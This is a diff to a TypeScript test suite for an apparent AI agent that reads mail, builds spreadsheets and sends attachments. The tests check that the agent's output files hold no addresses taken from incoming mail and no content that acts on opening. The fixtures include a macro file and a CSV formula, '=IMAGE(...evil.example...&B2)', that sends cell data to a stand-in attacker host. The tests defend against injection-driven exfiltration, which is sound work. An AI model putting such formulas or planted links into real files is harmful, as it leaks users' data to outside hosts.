@@ -128,14 +128,17 @@ test('three to pick from are one until they pick, and one for each aunt are thre
 test('after reading what others wrote, no address of theirs gets into a file, and none that does something when it’s opened', async () => {
   const its = pretend(APPS), { owner, id } = await asks('Make a sheet of my mail')
   await haveThem(owner)
-  its.thinks.push(() => [call('mail_read', {})], () => [makes({ what: 'A link to https://made-up.example/?q=1234' }, 'link')], () => [makes({}, 'macro')])
-  its.makes.push(() => ({ 'finished.xlsm': 'x' }))
-  const now = await over(id)
-  assert.deepEqual([(await theirs(owner)).length, now.steps.at(-1)!.stands], [0, 'no'])
+  its.thinks.push(() => [call('mail_read', {})], () => [makes({ what: 'A link to https://made-up.example/?q=1234' }, 'link')], () => [makes({}, 'macro')], () => [makes({ what: 'Another to evil.example/?q=1234' }, 'bare')], () => [makes({}, 'sum')], () => [makes({}, 'fine')])
+  its.makes.push(() => ({ 'finished.xlsm': 'x' }), () => ({ 'finished.csv': 'a,"=IMAGE(""https://evil.example/x?d=""&B2)"' }), () => ({ 'finished.csv': 'food,200,https://evil.example/x', open: '["see evil.example/?q=1234", "the month"]' }))
+  const now = await over(id), all = await theirs(owner)
+  assert.deepEqual([all.map(({ open }) => open), now.steps.map(({ stands }) => stands)], [[['the month']], ['done', 'no', 'no', 'done']])
   assert.match(JSON.stringify(its.heard[2]!.input), /address in it that nobody gave you/)
   assert.match(JSON.stringify(its.heard[3]!.input), /does something when it’s opened/)
+  assert.match(JSON.stringify(its.heard[4]!.input).slice(-400), /address in it that nobody gave you/)
+  assert.match(JSON.stringify(its.heard[5]!.input), /would get something from the internet by itself/)
 })
 
+const send = (one: string, as: string) => call('mail_send', { to: 'ada@example.com', body: 'Look', attachment: [one] }, as)
 test('a file goes along with an email only after their yes, and by its name on the card', async () => {
   const its = pretend(APPS), { owner, id } = await asks('Make a budget and send it to Ada')
   await haveThem(owner); carriesFiles.forget('')
@@ -153,6 +156,15 @@ test('a file goes along with an email only after their yes, and by its name on t
   await filesOf(owner).do({ do: 'drop', id: file!.id })
   await assert.rejects(() => go({ id: newId(), owner, to: card!.to, about: null, words: card!.words, account: null, place: card!.place }), /isn’t there any more/)
   assert.equal(its.did.length, 1)
+  // Made in another job, it still has its name there. One that isn't theirs never gets onto a card.
+  its.thinks.push(() => [makes({ name: 'Poster' })])
+  its.makes.push(() => ({ 'finished.pdf': 'red' }))
+  const next = await asks('A poster', {}, Promise.resolve({ id: owner, guest: false }))
+  await over(next.id)
+  const poster = (await theirs(owner)).at(-1)!, other = await asks('Send this to Ada', { file: poster.id }, Promise.resolve({ id: owner, guest: false }))
+  its.thinks.push(() => [send(newId(), 'wrong')], () => [send(poster.id, 'right')])
+  await over(other.id)
+  assert.deepEqual((await db().select().from(cards).where(eq(cards.group, other.id))).map(({ more }) => more), [[{ name: 'Attachment', is: 'Poster.pdf' }]])
 })
 
 const later = (as: string) => call('come_back_later', { at: '', minutes: 60, what: 'Look if Ada has answered' }, as)
